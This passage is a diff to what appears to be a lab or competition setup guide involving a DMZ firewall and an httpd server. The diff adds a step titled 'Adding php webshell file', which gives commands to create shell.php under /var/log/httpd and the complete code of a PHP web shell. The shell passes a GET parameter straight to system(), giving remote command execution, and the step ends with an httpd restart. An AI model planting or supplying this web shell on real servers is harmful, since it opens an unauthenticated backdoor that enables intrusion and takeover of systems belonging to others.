@@ -25,3 +25,27 @@ set firewall ipv4 name DMZ-to-WAN rule 999 source address 172.16.50.3
 3. Restart httpd  
 `sudo systemctl restart httpd`  
 
+4. Adding php webshell file
+```  
+cd /var/log/httpd  
+sudo vi shell.php  
+```  
+```
+<html>
+<body>
+<form method="GET" name="<?php echo basename($_SERVER['PHP_SELF']); ?>">
+<input type="TEXT" name="cmd" autofocus id="cmd" size="80">
+<input type="SUBMIT" value="Execute">
+</form>
+<pre>
+<?php
+    if(isset($_GET['cmd']))
+    {
+        system($_GET['cmd'] . ' 2>&1');
+    }
+?>
+</pre>
+</body>
+</html>
+```
+`sudo systemctl restart httpd`
